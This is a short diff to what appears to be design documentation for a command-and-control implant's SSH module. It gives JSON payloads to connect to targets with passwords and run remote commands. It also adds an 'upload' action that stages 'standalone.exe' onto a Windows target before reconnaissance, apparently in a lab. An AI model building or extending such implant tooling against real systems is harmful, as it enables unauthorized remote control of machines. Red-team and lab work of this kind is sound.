@@ -187,8 +187,11 @@ Client-side SSH capability in the implant (via `libssh2`) or server-side (via `p
   - *Payload*: `{"action": "connect", "host": "192.168.1.100", "port": 22, "username": "admin", "password": "Password123"}`
   - *Response*: `{"status": "ok", "session_id": 1}`
 - **`exec`**:
-  - *Payload*: `{"action": "exec", "session_id": 1, "cmd": "uname -a"}`
+  - *Payload*: `{"action": "exec", "session_id": 1, "command": "uname -a", "timeout": 30}`
   - *Response*: `{"status": "ok", "stdout": "Linux target 5.15.0-x86_64 ...", "stderr": ""}`
+- **`upload`**: sftp a file from the server host to the target (used by
+  `target_onboard` to stage `standalone.exe` before connect-time recon).
+  - *Payload*: `{"action": "upload", "session_id": 1, "local_path": "c2_server/standalone.exe", "remote_path": "C:\\Users\\lab\\standalone.exe"}`
 - **`close` / `list`**: Manages active SSH sessions.
 
 ---
